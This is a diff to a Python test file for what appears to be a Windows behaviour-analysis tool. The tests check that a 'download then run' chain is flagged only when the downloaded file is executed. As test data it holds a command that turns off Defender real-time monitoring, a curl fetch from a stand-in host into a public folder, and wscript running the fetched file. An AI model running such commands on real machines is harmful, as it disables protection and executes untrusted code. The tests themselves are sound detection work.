@@ -436,3 +436,18 @@ async def test_defender_scripts_run_from_a_file_not_the_command_line():
     assert await run_script_file(g, "w", "Set-MpPreference -DisableRealtimeMonitoring $true", "x.ps1") == "ok"
     assert g.copied[r"C:\yemu-tools\x.ps1"].startswith(b"\xef\xbb\xbfSet-MpPreference")
     assert "MpPreference" not in g.ran[0] and r"& 'C:\yemu-tools\x.ps1'" in g.ran[0]
+
+
+def test_a_download_is_not_taken_for_running_it():
+    def run(path, cmdline):
+        return {"type": "process", "action": "execute", "pid": "7", "path": path, "cmdline": cmdline, "result": ""}
+
+    start = run("C:\\Windows\\System32\\cmd.exe", "cmd.exe /c C:\\yemu-1\\a.bat")
+    fetch = run("C:\\Windows\\System32\\curl.exe", "curl.exe -s http://a.example/x -o C:\\Users\\Public\\x.txt")
+    chains = [
+        r["text"] for r in analyse([start, fetch, dict(fetch)], kind="windows")["reasons"] if r["kind"] == "chain"
+    ]
+    assert chains == []  # reported twice (Procmon and Sysmon), still only a download
+    opened = run("C:\\Windows\\System32\\wscript.exe", "wscript C:\\Users\\Public\\x.txt")
+    chains = [r["text"] for r in analyse([start, fetch, opened], kind="windows")["reasons"] if r["kind"] == "chain"]
+    assert chains == ["Downloaded c:\\users\\public\\x.txt and ran it"]
